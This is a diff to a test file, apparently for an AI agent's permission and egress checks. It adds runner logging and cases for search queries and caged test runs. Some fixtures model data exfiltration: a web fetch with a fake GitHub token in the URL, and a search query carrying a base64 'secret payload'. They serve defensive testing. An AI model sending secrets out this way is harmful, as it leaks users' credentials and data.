@@ -182,8 +182,10 @@ def run_case(case: dict, tmp: Path, monkeypatch) -> dict:
                         lambda cmd, args, perms: " ROUTE(inline-file).")
     if stub.get("runner"):
         from delfin.agent import caged_test_runners as ctr
-        monkeypatch.setattr(ctr, "admitted_runners",
-                            lambda cmd, cwd, ws: ["pinned-runner"])
+        def _runners(cmd, cwd, ws):
+            log.append(["runners", cmd, str(cwd), str(ws)])
+            return ["pinned-runner"]
+        monkeypatch.setattr(ctr, "admitted_runners", _runners)
     if stub.get("named_hosts_raise"):
         from delfin.agent import egress_proxy as ep
 
@@ -341,6 +343,8 @@ HAND = [
     dict(id="net/fetch-secret", tool="web_fetch",
          args={"url": "https://example.org/?k=ghp_" + "b" * 36}),
     dict(id="net/search", tool="web_search", args={"query": "xtb manual"}),
+    dict(id="net/search-secret", tool="web_search",
+         args={"query": "aGVsbG8gd29ybGQgdGhpcyBpcyBhIHNlY3JldCBwYXlsb2Fk" * 3}),
     dict(id="net/search-bypass", tool="web_search", mode="bypassPermissions",
          args={"query": "xtb manual"}),
     # ---- run_tests in a locked folder
@@ -555,6 +559,9 @@ HAND = [
        stub={"cage": True}),
     _b("bash/caged-test-runner", "npm test", attend=True,
        stub={"cage": True, "runner": True}),
+    dict(id="bash/caged-test-runner-cwd", tool="bash", attend=True,
+         args={"command": "npm test", "cwd": "tests"},
+         stub={"cage": True, "runner": True}),
     _b("bash/caged-channel-raises", "npm test", attend=True,
        stub={"cage": True, "runner": True, "channel_raises": True}),
     _b("bash/caged-classifier-no", "make build", attend=True,
